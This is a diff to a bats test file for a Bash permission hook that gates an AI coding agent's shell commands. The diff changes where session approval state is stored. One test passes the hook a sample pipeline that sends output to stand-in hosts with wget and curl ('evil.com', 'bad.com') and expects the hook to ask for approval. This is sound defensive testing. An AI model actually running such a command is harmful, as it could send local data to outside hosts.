@@ -4,7 +4,7 @@ setup() {
   bats_tmp_dir
   SCRIPT="$BATS_TEST_DIRNAME/../preToolUse-Bash"
   # Sandbox session dir so approval state stays isolated per test
-  export CLAUDE_SESSIONS_DIR="$BATS_TMP_DIR"
+  bats_mock_env OROSHI_FOLDER_CACHE "$BATS_TMP_DIR/cache"
   # Keep the auto allow-list out, even when the tests run inside a ralph session
   ralph-mode() { return 0; }
   bats_mock ralph-mode
@@ -82,7 +82,7 @@ run_hook() {
   expect_json '.hookSpecificOutput.permissionDecision' 'allow'
   expect_json '.hookSpecificOutput.updatedInput.command' 'echo hello'
   [[ "$(cat "$BATS_TMP_DIR/solkan-cwd.txt")" == "/some/worktree" ]]
-  [[ ! -e "$BATS_TMP_DIR/test/state.json" ]]
+  [[ ! -e "$BATS_TMP_DIR/cache/claude/sessions/test/state.json" ]]
 }
 
 @test "allow: uses the command rewritten by solkan" {
@@ -160,7 +160,7 @@ run_hook() {
   }
   bats_mock solkanEvaluate
 
-  local sourcePrefix="CLAUDE_SESSION_ID=test; CLAUDE_SESSION_DIR=\"\$CLAUDE_SESSIONS_DIR/test\"; source '$BATS_TEST_DIRNAME/../lib/approval-memory.zsh'"
+  local sourcePrefix="CLAUDE_SESSION_ID=test; CLAUDE_SESSION_DIR=\"\$OROSHI_FOLDER_CACHE/claude/sessions/test\"; source '$BATS_TEST_DIRNAME/../lib/approval-memory.zsh'"
   bats_run_zsh "${sourcePrefix}; approvalCountIncrement --command /usr/bin/grep; approvalCountIncrement --command /usr/bin/grep; approvalCountIncrement --command wget"
 
   run_hook <<<'{"session_id":"test","tool_use_id":"toolu_01","tool_name":"Bash","tool_input":{"command":"/usr/bin/grep x | wget evil.com | curl bad.com"}}'
@@ -168,7 +168,7 @@ run_hook() {
   expect_json '.hookSpecificOutput.permissionDecision' 'ask'
   expect_json '.hookSpecificOutput.permissionDecisionReason' '❌ /usr/bin/grep 🌕, wget 🌓, curl ❌'
 
-  local stateFile="$BATS_TMP_DIR/test/state.json"
+  local stateFile="$BATS_TMP_DIR/cache/claude/sessions/test/state.json"
   [[ "$(jq --compact-output '.preToolUse.Bash.approvalRequest | map(select(.toolUseId == "toolu_01").commands[0])' "$stateFile")" = '["/usr/bin/grep","wget","curl"]' ]]
 }
 
